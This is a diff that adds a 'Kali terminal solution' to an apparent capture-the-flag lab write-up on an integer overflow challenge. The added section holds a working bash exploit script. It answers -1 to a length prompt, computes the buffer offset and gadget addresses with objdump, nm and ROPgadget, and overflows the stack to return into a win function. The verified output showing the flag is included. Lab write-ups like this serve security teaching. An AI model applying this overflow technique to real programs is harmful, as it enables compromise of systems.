@@ -118,6 +118,39 @@ protections: arch=amd64 RELRO=Partial canary=False NX=True PIE=False
 
 **Why it works:** -1 satisfies `len > 64 == false`, and the cast makes the read limit 2^64−1, so the overflow reaches the return address.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s07 -->
+_File: `challenges/pwn/scripts/lab/solves/s07_integer_overflow.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 07 Integer overflow from a Kali terminal: answer -1 to the length prompt, then send an overflow payload.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+cd ../public/07
+off=$(( $(objdump -d -M intel ./chall | awk '/<vuln>:/,/^$/' | grep -B3 'call.*<read_n>' | grep -o 'rbp-0x[0-9a-f]*' | head -1 | cut -d- -f2) + 8 ))   # buffer passed to read_n
+win=$(nm ./chall | awk '$3=="win"{print "0x"$1}')
+ret=$(ROPgadget --binary ./chall --only ret | awk '/: ret$/ && !f {print $1; f=1}')
+echo "[*] offset $off, win $win"
+{ echo -1; python3 -c "import sys,struct; sys.stdout.buffer.write(b'A'*$off + struct.pack('<QQ', $ret, $win))"; } | ./chall | tee /tmp/o07 | tail -2
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/o07 | head -1)"
+```
+<!-- END demo-kali s07 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s07 -->
+```text
+$ bash solves/s07_integer_overflow.sh
+[*] offset 72, win 0x00000000004013a8
+FLAG{minus_one_is_very_large}
+
+[+] FLAG: FLAG{minus_one_is_very_large}
+```
+<!-- END demo-kali-output s07 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
